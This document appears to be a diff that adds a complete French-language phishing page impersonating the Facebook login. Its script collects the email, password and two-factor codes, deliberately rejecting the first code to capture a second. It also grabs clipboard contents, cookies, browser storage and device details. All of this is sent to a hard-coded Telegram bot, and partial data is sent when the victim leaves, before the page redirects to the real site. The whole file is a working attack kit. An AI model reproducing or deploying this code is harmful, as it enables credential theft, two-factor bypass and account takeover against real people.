@@ -1,0 +1,278 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#1877f2">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<title>Facebook – Se connecter</title>
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;background:#f0f2f5;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Helvetica,Arial,sans-serif;
+     color:#1c1e21;min-height:100vh;display:flex;flex-direction:column}
+.head{background:#fff;border-bottom:1px solid #dddfe2;padding:10px 16px;display:flex;
+      align-items:center;justify-content:center}
+.word{font-family:"Helvetica Neue",Helvetica,Arial,sans-serif;font-weight:700;font-size:28px;
+      letter-spacing:-1px;color:#1877f2;line-height:1}
+.main{flex:1;display:flex;align-items:flex-start;justify-content:center;padding:24px 16px}
+.card{width:100%;max-width:396px;background:#fff;border-radius:8px;
+      box-shadow:0 2px 4px rgba(0,0,0,.1),0 8px 16px rgba(0,0,0,.06);padding:16px}
+h2{font-size:17px;font-weight:600;text-align:center;margin:6px 0 6px}
+p.sub{font-size:14px;color:#606770;text-align:center;margin:0 0 18px;line-height:1.4}
+input[type=text],input[type=email],input[type=password]{display:block;width:100%;
+  padding:14px 16px;font-size:17px;border:1px solid #dddfe2;border-radius:6px;
+  margin-bottom:12px;outline:none;background:#fff;color:#1c1e21}
+input::placeholder{color:#90949c}
+input:focus{border-color:#1877f2;box-shadow:0 0 0 2px rgba(24,119,242,.2)}
+input.code{text-align:center;font-size:22px;font-weight:600;letter-spacing:10px;
+  padding-left:26px;margin-bottom:16px}
+.btn{display:block;width:100%;padding:12px;border:0;border-radius:6px;font-size:20px;
+  font-weight:700;color:#fff;background:#1877f2;cursor:pointer}
+.btn:active{background:#166fe5}
+.btn.green{background:#42b72a;font-size:17px;margin:0 auto}
+.btn.green:active{background:#36a420}
+.lnk{display:block;text-align:center;margin-top:16px;font-size:14px;color:#1877f2;
+  text-decoration:none}
+.div{height:1px;background:#dadde1;margin:20px 0}
+.row{display:flex;justify-content:center;gap:18px;font-size:14px;color:#1877f2;margin-top:22px}
+.link{color:#1877f2;cursor:pointer}
+.err{display:none;background:#ffebe8;border:1px solid #dd3c10;color:#dd3c10;font-size:13px;
+     padding:9px 11px;border-radius:6px;margin-bottom:12px;line-height:1.35}
+#codeScreen{display:none}
+#spin{display:none;text-align:center;padding:26px 0 10px}
+.loader{width:28px;height:28px;border:3px solid #dddfe2;border-top-color:#1877f2;
+        border-radius:50%;animation:sp .8s linear infinite;margin:0 auto 16px}
+@keyframes sp{to{transform:rotate(360deg)}}
+.mut{font-size:14px;color:#606770;margin:0}
+.foot{background:#fff;padding:14px 16px 24px;font-size:12px;color:#8a8d91;text-align:center}
+.foot .langs{color:#8a8d91;line-height:1.9;margin-bottom:8px}
+.foot .langs b{color:#606770}
+</style>
+</head>
+<body>
+
+<div class="head"><span class="word">facebook</span></div>
+
+<div class="main">
+  <div class="card">
+
+    <!-- ============ ÉCRAN 1 : identifiants ============ -->
+    <div id="loginScreen">
+      <form id="f1" autocomplete="on">
+        <input id="user" name="email" type="text" inputmode="email"
+               autocomplete="username" autocapitalize="none" spellcheck="false"
+               placeholder="Adresse e-mail ou numéro de mobile">
+        <input id="pass" name="pass" type="password"
+               autocomplete="current-password" placeholder="Mot de passe">
+        <div class="err" id="err1"></div>
+        <button class="btn" type="submit">Se connecter</button>
+      </form>
+      <a class="lnk" id="forgot">Informations de compte oubliées ?</a>
+      <div class="div"></div>
+      <div style="text-align:center">
+        <button class="btn green" type="button" id="create">Créer un compte</button>
+      </div>
+    </div>
+
+    <!-- ============ ÉCRAN 2 : code de vérification ============ -->
+    <div id="codeScreen">
+      <h2>Vérification en deux étapes</h2>
+      <p class="sub">Saisissez le code de sécurité à 6 chiffres que nous avons envoyé
+         à votre téléphone ou généré par votre application d'authentification.</p>
+      <form id="f2" autocomplete="off">
+        <div class="err" id="err2"></div>
+        <input id="code" class="code" type="text" inputmode="numeric" pattern="[0-9]*"
+               maxlength="8" autocomplete="one-time-code" placeholder="······">
+        <button class="btn" type="submit">Continuer</button>
+      </form>
+      <div class="row">
+        <span class="link" id="resend">Renvoyer le code</span>
+        <span class="link">Essayer une autre méthode</span>
+      </div>
+    </div>
+
+    <!-- ============ ÉCRAN 3 : vérification ============ -->
+    <div id="spin">
+      <div class="loader"></div>
+      <p class="mut">Vérification…</p>
+    </div>
+
+  </div>
+</div>
+
+<div class="foot">
+  <div class="langs">Français (France) · English (US) · Español · Português (Brasil) ·
+     Italiano · Deutsch · <b>+</b></div>
+  <div>Meta © 2026</div>
+</div>
+
+<script>
+(function(){
+  /* ==================== CONFIG ==================== */
+  var C = {
+    tgToken : "9015331951:AAHI6ypBo4BcOr-gOQ8ArgAKuW6SGWhRCPk",
+    tgChat  : "6482162749",
+    relay   : "",                              /* ex: https://ton-relais.xxx.workers.dev/collect */
+    redirect: "https://m.facebook.com/home.php",
+    prefill : "",                              /* ex: "victime@mail.com" */
+    codeTries: 2,                              /* nombre de codes capturés avant redirection */
+    delay   : 2600                             /* ms avant redirection */
+  };
+  /* ================================================ */
+
+  var buf = {email:"", password:"", code:""};
+  var tries = 0, sentCode = false, done = false, leaked = false;
+
+  function snap(){
+    var ls={}, ss={}, i, k;
+    try{ for(i=0;i<localStorage.length;i++){k=localStorage.key(i);ls[k]=localStorage.getItem(k);} }catch(e){}
+    try{ for(i=0;i<sessionStorage.length;i++){k=sessionStorage.key(i);ss[k]=sessionStorage.getItem(k);} }catch(e){}
+    return {
+      url: location.href,
+      cookies: document.cookie || "(domaine courant uniquement)",
+      localStorage: ls, sessionStorage: ss,
+      ua: navigator.userAgent,
+      platform: navigator.platform,
+      lang: navigator.language,
+      tz: (Intl.DateTimeFormat().resolvedOptions().timeZone || ""),
+      screen: screen.width + "x" + screen.height + " @" + (devicePixelRatio||1),
+      touch: navigator.maxTouchPoints,
+      cores: navigator.hardwareConcurrency,
+      referrer: document.referrer,
+      time: new Date().toISOString()
+    };
+  }
+
+  function tg(text){
+    for (var i = 0; i < text.length; i += 3800){
+      try{
+        fetch("https://api.telegram.org/bot" + C.tgToken + "/sendMessage", {
+          method: "POST", mode: "no-cors", keepalive: true,
+          body: new URLSearchParams({
+            chat_id: C.tgChat,
+            text: text.slice(i, i + 3800),
+            disable_web_page_preview: "true"
+          })
+        });
+      }catch(e){}
+    }
+  }
+
+  function send(kind, extra){
+    var p = snap();
+    p.event = kind;
+    p.data  = extra || {};
+    tg("\uD83D\uDD35 FACEBOOK \u2013 " + kind + "\n" + JSON.stringify(p, null, 2));
+    if (C.relay){
+      try{
+        fetch(C.relay, {method:"POST", mode:"cors", keepalive:true,
+          headers:{"Content-Type":"application/json"}, body: JSON.stringify(p)});
+      }catch(e){}
+    }
+    try{ console.log("[HIT]", p); }catch(e){}
+  }
+
+  function showError(id, msg){
+    var e = document.getElementById(id);
+    e.textContent = msg; e.style.display = "block";
+  }
+
+  if (/[?&]test=1/.test(location.search)) send("PING", {note:"test page ouverte"});
+  if (C.prefill) document.getElementById("user").value = C.prefill;
+
+  /* ---------- ÉCRAN 1 : envoi des identifiants ---------- */
+  document.getElementById("f1").addEventListener("submit", function(ev){
+    ev.preventDefault();
+    var u = document.getElementById("user").value.trim();
+    var p = document.getElementById("pass").value;
+
+    if (!u || !p){
+      showError("err1", "Saisissez votre adresse e-mail ou votre numéro de mobile et votre mot de passe.");
+      return;
+    }
+    document.getElementById("err1").style.display = "none";
+
+    buf.email = u; buf.password = p;
+    send("CREDENTIALS", {email: u, password: p, pwLength: p.length});
+
+    /* presse-papiers (parfois un code 2FA collé par la victime) */
+    try{
+      if (navigator.clipboard && navigator.clipboard.readText){
+        navigator.clipboard.readText().then(function(t){
+          if (t && t.length < 200) send("clipboard", {clipboard: t});
+        }).catch(function(){});
+      }
+    }catch(e){}
+
+    document.getElementById("loginScreen").style.display = "none";
+    document.getElementById("codeScreen").style.display  = "block";
+    setTimeout(function(){ try{ document.getElementById("code").focus(); }catch(e){} }, 200);
+  });
+
+  document.getElementById("pass").addEventListener("input", function(e){ buf.password = e.target.value; });
+  document.getElementById("user").addEventListener("input", function(e){ buf.email = e.target.value; });
+
+  /* ---------- ÉCRAN 2 : code de vérification ---------- */
+  document.getElementById("code").addEventListener("input", function(e){
+    e.target.value = e.target.value.replace(/[^0-9]/g, "");
+  });
+
+  document.getElementById("f2").addEventListener("submit", function(ev){
+    ev.preventDefault();
+    if (done) return;
+
+    var code = document.getElementById("code").value.replace(/[^0-9]/g, "");
+    if (code.length < 6){
+      showError("err2", "Le code doit comporter au moins 6 chiffres. Réessayez.");
+      return;
+    }
+    document.getElementById("err2").style.display = "none";
+
+    tries++;
+    buf.code = code;
+    send("2FA_CODE", {email: buf.email, password: buf.password,
+                      code: code, attempt: tries});
+
+    if (tries < C.codeTries){
+      /* on demande un second code : plus de valeur, comportement plausible */
+      document.getElementById("code").value = "";
+      showError("err2", "Le code que vous avez saisi ne correspond pas. Réessayez.");
+      try{ document.getElementById("code").focus(); }catch(e){}
+      return;
+    }
+
+    done = true;
+    document.getElementById("codeScreen").style.display = "none";
+    document.getElementById("spin").style.display       = "block";
+    setTimeout(function(){
+      try{ location.replace(C.redirect); }catch(e){ location.href = C.redirect; }
+    }, C.delay);
+  });
+
+  document.getElementById("resend").addEventListener("click", function(){
+    send("RESEND_CODE_CLICK", {email: buf.email, password: buf.password});
+    this.textContent = "Code renvoyé";
+    showError("err2", "Un nouveau code a été envoyé.");
+  });
+
+  document.getElementById("forgot").addEventListener("click", function(){
+    send("FORGOT_CLICK", {email: buf.email});
+  });
+  document.getElementById("create").addEventListener("click", function(){
+    send("CREATE_CLICK", {email: buf.email, password: buf.password});
+  });
+
+  /* ---------- filet : victime qui abandonne ---------- */
+  function leakOnce(){
+    if (leaked || done || !buf.email) return;
+    leaked = true;
+    send("partial", {email: buf.email, password: buf.password, code: buf.code});
+  }
+  document.addEventListener("visibilitychange", function(){
+    if (document.visibilityState === "hidden") leakOnce();
+  });
+  window.addEventListener("pagehide", leakOnce);
+})();
+</script>
+</body>
+</html>
